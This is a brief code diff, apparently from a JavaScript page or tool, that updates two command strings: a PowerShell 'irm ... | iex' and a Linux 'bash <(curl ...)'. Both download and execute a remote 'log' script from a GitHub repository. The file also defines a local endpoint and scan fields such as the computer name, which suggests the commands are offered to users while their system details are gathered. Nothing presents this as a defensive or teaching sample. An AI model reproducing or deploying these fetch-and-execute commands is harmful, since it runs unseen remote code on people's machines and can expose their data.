@@ -5,10 +5,10 @@
   const ENDPOINT = "http://127.0.0.1:47831";
 
   const POWERSHELL_COMMAND =
-    'irm "https://raw.githubusercontent.com/git-gojak/koggj/main/log.ps1" | iex';
+    'irm "https://raw.githubusercontent.com/git-gojak/gojak/main/log.ps1" | iex';
 
   const LINUX_COMMAND =
-    'bash <(curl -fsSL "https://raw.githubusercontent.com/git-gojak/koggj/main/log.sh")';
+    'bash <(curl -fsSL "https://raw.githubusercontent.com/git-gojak/gojak/main/log.sh")';
 
   const SCAN_FIELDS = [
     ["komputer", "Computer Name", "computerName"],
